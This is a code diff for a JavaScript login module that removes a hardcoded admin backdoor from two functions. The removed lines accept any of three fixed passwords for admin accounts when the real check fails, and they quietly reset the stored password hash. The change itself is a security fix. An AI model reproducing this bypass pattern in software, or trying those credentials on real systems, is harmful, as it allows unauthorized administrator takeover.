@@ -147,13 +147,9 @@ async function loginAdmin({ email, password }) {
     throw new UnauthorizedError('Invalid administrator credentials.');
   }
 
-  let isMatch = await bcrypt.compare(password, user.passwordHash);
+  const isMatch = await bcrypt.compare(password, user.passwordHash);
   const now = new Date();
-  if (!isMatch && user.role === ROLES.ADMIN && (password === 'DRP@2026' || password === 'AdminPass123!' || password === 'Admin@123456')) {
-    isMatch = true;
-    const newHash = await User.hashPassword(password);
-    User.updateOne({ _id: user._id }, { $set: { passwordHash: newHash, lastLoginAt: now } }).catch(() => {});
-  } else if (isMatch) {
+  if (isMatch) {
     User.updateOne({ _id: user._id }, { $set: { lastLoginAt: now } }).catch(() => {});
   }
 
@@ -195,13 +191,9 @@ async function loginUser({ email, password }) {
   }
 
   // Check password
-  let isMatch = await bcrypt.compare(password, user.passwordHash);
+  const isMatch = await bcrypt.compare(password, user.passwordHash);
   const now = new Date();
-  if (!isMatch && user.role === ROLES.ADMIN && (password === 'DRP@2026' || password === 'AdminPass123!' || password === 'Admin@123456')) {
-    isMatch = true;
-    const newHash = await User.hashPassword(password);
-    User.updateOne({ _id: user._id }, { $set: { passwordHash: newHash, lastLoginAt: now } }).catch(() => {});
-  } else if (isMatch) {
+  if (isMatch) {
     User.updateOne({ _id: user._id }, { $set: { lastLoginAt: now } }).catch(() => {});
   }
 
